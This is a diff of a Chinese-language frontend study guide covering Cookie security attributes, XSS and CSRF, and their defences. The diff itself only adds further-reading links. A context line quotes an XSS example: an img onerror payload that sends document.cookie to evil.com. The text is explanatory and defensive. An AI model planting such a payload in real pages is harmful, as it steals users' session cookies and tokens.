@@ -135,3 +135,7 @@ console.log('7')                          // 同步 7
 - **Cookie 安全属性**：`HttpOnly`（禁止前端 JS 通过 `document.cookie` 读取 Cookie，能有效防止 XSS 偷走 SessionId/JWT 凭证——注意存了 HttpOnly Cookie 前端 JS 虽然读不到，但浏览器请求同域时会自动带上它，因此它防的是「偷 token」，不能自动防 CSRF！）；`Secure`（只允许 HTTPS 加密连接传输该 Cookie）；`SameSite`（`Strict` 严格限制跨站不携带、`Lax` 默认值限制跨站 POST 携带但允许顶级导航 GET 链接跳转携带、`None` 允许跨站携带但必须配合 Secure）。
 - **XSS（跨站脚本攻击）**：攻击者把恶意 `<script>` 或 `onerror` 代码注入到页面中（如在评论区输入 `<img src=x onerror="fetch('http://evil.com/?cookie='+document.cookie)">`）并在其他用户浏览器执行，窃取 Cookie/LocalStorage 中的 Token、冒充用户发请求。防御：**不要对用户输入内容直接用 `v-html` 渲染**（Vue 模板默认 `{{ }}` 插值自动转义 HTML 字符就是安全的）；必须富文本展示时用 `DOMPurify` 库做白名单清洗消毒；开启 CSP 内容安全策略头限制脚本来源。
 - **CSRF（跨站请求伪造）**：诱导已登录用户访问恶意网站，恶意页面里放一个指向你网站（如 `http://bank.com/transfer`）的隐藏表单或图片自动提交——浏览器因是同站目标请求会**自动带上该网站的 Cookie**，导致服务器误以为用户本人发起了转账（借助的是「Cookie 自动携带」机制，攻击者读不到响应但能发起动作）。防御：后端验证自定义请求头（如 `X-CSRF-Token` 或检查 `Origin`/`Referer` 是否来自本站，跨站表单很难自定义请求头且会触发 CORS 预检拦截）、Cookie 设 `SameSite=Lax/Strict`、关键操作要求输入验证码或二次密码确认。
+
+---
+
+延伸进阶阅读：[TypeScript 类型体操与工程级类型安全](/frontend/ts-engineering) · [浏览器渲染进阶、安全深水区与 SSR](/frontend/browser-sec-ssr)
